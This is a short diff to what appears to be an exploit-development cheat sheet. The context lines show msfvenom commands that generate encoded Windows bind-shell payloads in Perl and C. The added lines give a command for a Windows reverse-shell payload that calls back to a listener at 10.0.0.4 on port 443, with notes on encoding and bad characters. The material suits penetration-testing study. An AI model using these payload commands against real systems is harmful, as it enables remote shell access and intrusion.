@@ -82,6 +82,8 @@ Exploit and execute attacking command at a specific address
 Sample msfvenom
 * In Perl: `msfvenom -p windows/shell_bind_tcp -e x86/shikata_ga_nai -b ‘\x00\x0a’ -f perl EXITFUNC=seh LPORT=4444 `
 * In C: `msfvenom -p windows/shell_bind_tcp -e x86/shikata_ga_nai -b ‘\x00\x0a’ -f c EXITFUNC=seh LPORT=4444 `
+* Use Exit Thread to avoid program crash `root@kali:~# msfvenom -p windows/shell_reverse_tcp LHOST=10.0.0.4 LPORT=443
+EXITFUNC=thread -f c –e x86/shikata_ga_nai -b "\x00\x0a\x0d"`
 * -p –payload name
 * -e –encode format
 * -b –bad characters to omit <======= (In this case “\x00” and “\x0a”)
